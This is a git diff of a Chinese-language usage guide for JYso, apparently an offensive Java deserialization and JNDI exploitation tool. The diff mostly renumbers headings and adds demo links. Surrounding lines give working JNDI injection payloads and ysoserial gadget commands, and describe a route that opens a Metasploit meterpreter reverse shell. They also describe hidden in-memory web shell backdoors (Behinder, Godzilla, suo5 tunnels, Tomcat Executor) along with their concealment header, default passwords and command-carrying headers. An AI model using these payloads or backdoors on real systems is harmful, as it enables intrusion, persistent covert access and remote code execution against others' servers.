@@ -158,7 +158,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230706103914.png)
 
-# 1.2 Echo使用
+# 2 Echo使用
 
 - 命令 `EX-AllEcho`：DFS 找 Request 命令执行回显
 - 命令 `EX-TomcatEcho`：Tomcat 命令执行回显
@@ -188,14 +188,16 @@ ${jndi:ldap://127.0.0.1:1389/TomcatBypass/E-TomcatEchoJndi}
 ${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/LWNoIENvb2tpZXNz}
 ```
 
+效果图：
+
+![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230627112538.png)
+
 + ysoserial
 ```
 java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" 
 ```
 
-效果图：
-
-![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230627112538.png)
+[![asciicast](https://asciinema.org/a/klr7MiYqJh0Pb58tggQPwIu1t.svg)](https://asciinema.org/a/klr7MiYqJh0Pb58tggQPwIu1t)
 
 - 支持tomcatBypass路由直接上线msf：
 - 使用msf的java/meterpreter/reverse_tcp开启监听
@@ -205,7 +207,7 @@ ldap://127.0.0.1:1389/TomcatBypass/E-Meterpreter/msf/[msf_ip]/[msf_port]
 
 ---
 
-# 1.3 内存马
+# 3 内存马
 
 解决 Shiro Header 头部过长问题：
 
@@ -278,31 +280,31 @@ rmi://127.0.0.1/E-MemShellClass
 
 + ysoserial
 ```
-java -jar JYso-[version].jar -y -g [Gadget] -p "[E-EX-MemShellClass]" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "[EX-MemShellClass]" 
 ```
 
-## 1.3.1 命令执行及后门类
+## 3.1 命令执行及后门类
 
 对于植入的内存马及恶意逻辑，首先为了隐藏内存马，通过逻辑进行了判断，需要在请求 Header 中添加 `Referer: https://QI4L.cn/ `，其次执行不同的逻辑：
 这个校验的 header 头部和值可以通过 `-hk "Referer" -hv "https://QI4L.cn/"` 来进行自定义指定。
 
-1. 如果是 <font color="orange">CMD</font> 内存马，程序会从 `X-Token-Data` 中读取待执行的命令，并将执行结果进行回显，这个头部可以通过 `-ch "testecho"` 来指定。
+1. 如果是 **CMD** 内存马，程序会从 `X-Token-Data` 中读取待执行的命令，并将执行结果进行回显，这个头部可以通过 `-ch "testecho"` 来指定。
 
-2. 如果是 <font color="orange">冰蝎 Shell</font> 内存马，可使用冰蝎客户端进行连接管理，密码 `p@ssw0rd`, 可以通过 `-pw "1qaz@WSX"` 来指定。
+2. 如果是 **冰蝎** Shell 内存马，可使用冰蝎客户端进行连接管理，密码 `p@ssw0rd`, 可以通过 `-pw "1qaz@WSX"` 来指定。
 
-3. 如果是 <font color="orange">哥斯拉 shell</font> 内存马，可使用哥斯拉客户端进行连接管理，pass 值设为 `p@ssw0rd`，key 设为 `key`，哥斯拉内存马同时支持了 RAW 和 Base64,可以通过 `-pw "1qaz@WSX" -gzk "evilkey"` 来指定。
+3. 如果是 **哥斯拉** shell 内存马，可使用哥斯拉客户端进行连接管理，pass 值设为 `p@ssw0rd`，key 设为 `key`，哥斯拉内存马同时支持了 RAW 和 Base64,可以通过 `-pw "1qaz@WSX" -gzk "evilkey"` 来指定。
 
-4. 如果是 <font color="orange"> suo5 </font> 内存马，则会直接创建一个 suo5 隧道，可以直接由 suo5 客户端进行连接，suo5 目前对支持了对自定义 Header 头部进行鉴权，生成时可以通过参数 `-hk "User-Agent" -hv "aaaawww"` 指定，如下可正常连接：
+4. 如果是  **suo5**  内存马，则会直接创建一个 suo5 隧道，可以直接由 suo5 客户端进行连接，suo5 目前对支持了对自定义 Header 头部进行鉴权，生成时可以通过参数 `-hk "User-Agent" -hv "aaaawww"` 指定，如下可正常连接：
 
    在配置中进行配置。
 
    项目地址：[https://github.com/zema1/suo5](https://github.com/zema1/suo5)，此项目还在积极更新中，会不定期更新相关代码支持相关功能。
 
-5. 如果是 <font color="orange"> WebSocket </font> 内存马，可使用 WebSocket 客户端进行链接，路径为 `/version.txt`，可以使用 `-u "/aaa"` 来指定。
+5. 如果是  **WebSocket**  内存马，可使用 WebSocket 客户端进行链接，路径为 `/version.txt`，可以使用 `-u "/aaa"` 来指定。
 
-6. 如果是 <font color="orange"> Tomcat Executor </font> 内存马，程序会从 Header 中的 `X-Token-Data` 中读取待执行的命令，并将执行结果在 Header `Server-token` 进行 Base64encode 回显，可以使用 `-ch "testecho"` 来指定。
+6. 如果是  **Tomcat Executor**  内存马，程序会从 Header 中的 `X-Token-Data` 中读取待执行的命令，并将执行结果在 Header `Server-token` 进行 Base64encode 回显，可以使用 `-ch "testecho"` 来指定。
 
-7. 如果是 <font color="orange"> Tomcat Upgrade </font> 内存马，需要指定 `Connection: Upgrade` 以及 `Upgrade: version.txt`，程序会从 Header 中的 `X-Token-Data` 中读取待执行的命令，并将结果放回 response 中回显，可以使用 `-u "/aaa" -ch "testecho"` 来指定。
+7. 如果是  **Tomcat Upgrade**  内存马，需要指定 `Connection: Upgrade` 以及 `Upgrade: version.txt`，程序会从 Header 中的 `X-Token-Data` 中读取待执行的命令，并将结果放回 response 中回显，可以使用 `-u "/aaa" -ch "testecho"` 来指定。
 
 ## 1.3.2 RMI 内存马
 
@@ -367,6 +369,8 @@ ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscoll
 ```
 java -jar JYso-[version].jar -y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000" 
 ```
+
+[![asciicast](https://asciinema.org/a/pJRKbt1dza4zb9nz8BaCJFWDt.svg)](https://asciinema.org/a/pJRKbt1dza4zb9nz8BaCJFWDt)
 
 ---
 
